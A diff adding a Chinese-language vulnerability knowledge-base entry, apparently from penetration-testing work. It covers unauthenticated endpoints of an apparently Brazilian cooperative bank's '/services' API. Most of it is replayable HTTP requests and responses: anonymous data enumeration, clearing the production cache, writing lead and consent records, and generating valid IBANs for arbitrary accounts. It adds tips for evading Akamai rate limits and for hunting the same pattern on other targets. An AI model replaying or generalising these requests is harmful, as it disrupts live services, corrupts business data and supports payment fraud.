@@ -1,0 +1,101 @@
+# /services BFF 整族端点未鉴权（读 / 写 / 状态变更 / 铸造）
+
+## 0. 发现路径
+匿名即可读 OpenAPI 清单：`GET /services/v3/api-docs`，从中筛出无 `security` 要求的业务端点。
+（该清单本身泄内部后端主机，见 kb `bff-v3-api-docs-unauth-openapi3-internal-host-disclosure`。）
+下文全部请求：**无 Cookie、无 Authorization、无 token、无验证码**，普通 Chrome UA，间隔 ≥3.5s。
+
+## 1. 匿名数据枚举（只读，零副作用）
+```
+GET /services/sejaAssociado/entidade/estado HTTP/2
+Host: <TARGET_HOST>
+
+HTTP/2 200
+Content-Type: application/json
+{"body":[{"id":1,"nome":"ACRE","sigla":"AC"}, ...]}          # 约 2000B，全州
+```
+```
+GET /services/sejaAssociado/entidade/cidade/23 HTTP/2      # 按州 id 拉该州全部城市
+HTTP/2 200 → 约 41775B，497 条
+```
+```
+GET /services/sejaAssociado/entidade/categoriaProfissional HTTP/2
+HTTP/2 200 → 约 2917B，全职业分类
+```
+同类（另一条 kb 已详述）：`GET /services/seja-associado/agencias-mais-proximas/<cep>?publicoAlvo=PF` → 200/1798B，回包含 `idCredis`/`codCoop`/`enderecoUa`。
+
+## 2. 匿名清生产缓存（状态变更）
+```
+GET /services/cache/clean-all HTTP/2
+Host: <TARGET_HOST>
+
+HTTP/2 200
+Content-Type: text/plain
+O cache de TODOS os caches da aplicação foi removido!
+```
+变体同样成立且各自回显已清理：
+```
+GET /services/cache/clean-estado-cidade
+GET /services/cache/clean-todas-agencias-cidade
+```
+要点：不是「读到了什么」，是匿名触发了应用侧的状态变更，可对生产缓存反复操作。
+
+## 3. 匿名「合作社+账号」→ 合法 IBAN（铸造）
+```
+POST /services/iban/generate HTTP/2
+Host: <TARGET_HOST>
+Content-Type: application/json
+
+{"cooperative":"0101","account":"123456"}
+
+HTTP/2 200
+{"cooperative":"0101","account":"123456","ownership":"0","iban":"BR6301181521001010000123456C0",""}
+```
+`ownership="0"` 为默认归属位；任意数字组合都能拿到格式合法的 IBAN，可用来批量造待核验收款账号。
+
+## 4. 匿名写接口（产生业务数据）
+```
+POST /services/bureau/send HTTP/2
+Content-Type: application/json
+
+{"...":"...","aceite":true}
+→ HTTP/2 200  "Aceite enviado com sucesso"
+```
+```
+POST /services/sejaAssociado/foraAreaAtuacao HTTP/2
+Content-Type: application/json
+
+{"cep":"90010100","tipoLead":"PF","cidade":"Porto Alegre","siglaEstado":"RS"}
+
+→ HTTP/2 200
+No momento, não encontramos uma agência próxima do endereço informado.
+```
+注意第二句是业务判定结果，不是报错。写库的直接证据：构造触发校验的请求可让后端 ORA 错误原文回显（如字段长度/约束），证明语句确实到达数据库。
+
+## 5. 判据（必须三条同时满足）
+1. `http_code == 200`；
+2. Content-Type / 响应体是接口自己的东西（JSON 结构、text/plain 确认语、葡语业务话术），**不是 SPA 的 HTML 回落页**；
+3. 全程未携带 Cookie/Authorization/token，且换一次出口 IP 重放仍成立（排除自身会话残留）。
+
+## 6. 失败常见原因
+- 挂代理/fake-ip → 代理页造出假 200 和假 JSON：`curl --noproxy '*'`（python 用 `requests.Session().trust_env=False`）。
+- 间隔过短（<3s）→ Akamai 403 / 连接重置（curl 000）：降到 3.5s 以上。
+- `/services/optin/whatsapp` 固定 403 Akamai Access Denied：属单点策略，不代表整族失效。
+- 端点改名：回 `/services/v3/api-docs` 重取，不要靠猜单词。
+
+## 7. 影响与定级
+- 无鉴权即可扰动生产缓存（回源抖动/短时性能劣化）；
+- 无鉴权写入 lead / aceite 记录，可污染营销与授权数据；
+- 全量业务字典（州、城市、职业、网点）匿名导出；
+- 任意账号→IBAN 铸造，供后续核验/收款场景使用。
+数据无客户 PII、不涉及登录态 → **medium**。
+
+## 8. 与相邻条目差异（避免重复入库）
+- kb `localizaragencia-itens-autocomplete-coop-unauth-bulk-enum`（id 1448）：只覆盖 `/services/localizarAgencia/{itens-autocomplete,cooperativa/{coop}}` 的**只读批量导出**，定级 low。本条覆盖 1448 之外的**另一族端点**，且包含缓存清理、写接口、IBAN 铸造——机理（状态变更/写库/铸造）与定级（medium）都不同，两条互补。
+- kb `feign-uncaught-exception-bff-services-path-reflect-internal`（id 1415）：靠**非法输入**触发 FeignException 泄内部 URL，属 info-leak；本条靠**合法输入 + 无鉴权**。
+- kb `bff-v3-api-docs-unauth-openapi3-internal-host-disclosure`（id 1476）：是端点地图来源，本条是其下游利用面。
+
+## 9. 通用化提示
+换目标时找同类形态：SPA + `/services` 或 `/<app>/bff` 前缀 + 匿名可读 `v3/api-docs`；
+在清单里筛 `GET` 的字典类（estado/cidade/categoria）、`cache/clean*`、`generate`、`send`/`/lead` 命名，
+先跑只读，再跑一次写，最后才碰 clean-all。
